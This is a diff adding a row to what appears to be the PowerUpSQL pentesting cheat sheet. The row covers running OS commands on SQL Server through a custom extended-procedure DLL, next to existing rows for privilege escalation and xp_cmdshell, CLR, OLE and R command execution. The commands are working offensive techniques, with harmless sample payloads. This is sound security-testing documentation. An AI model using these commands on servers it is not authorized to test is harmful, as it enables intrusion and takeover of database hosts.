@@ -26,6 +26,7 @@ Below is a list of some of the most common PowerUpSQL functions used during pent
 |Audit for Issues| `Invoke-SQLAudit -Verbose -Instance SQLServer1`
 |Escalate to sysadmin | `Invoke-SQLEscalatePriv -Verbose -Instance SQLServer1`
 |Execute OS commands: xp_cmdshell | `$Targets \| Invoke-SQLOSCmd -Verbose -Command "Whoami" -Threads 10`
+|Execute OS commands: Custom xp | `Create-SQLFileXpDll -OutFile c:\temp\test.dll -Command "echo test > c:\temp\test.txt" -ExportName xp_test -Verbose` <br> Host the test.dll on a share readable by the SQL Server service account. <br> `Get-SQLQuery -Verbose -Query "sp_addextendedproc 'xp_test', '\\yourserver\yourshare\myxp.dll'"` <br> `xp_test` <br> `sp_dropextendedproc 'xp_test'`
 |Execute OS commands: CLR | `$Targets \| Invoke-SQLOSCLR -Verbose -Command "Whoami"`
 |Execute OS commands: Ole Automation Procedures | `$Targets \| Invoke-SQLOSOle -Verbose -Command "Whoami"`
 |Execute OS commands: External Scripting - R | `$Targets \| Invoke-SQLOSR -Verbose -Command "Whoami"`
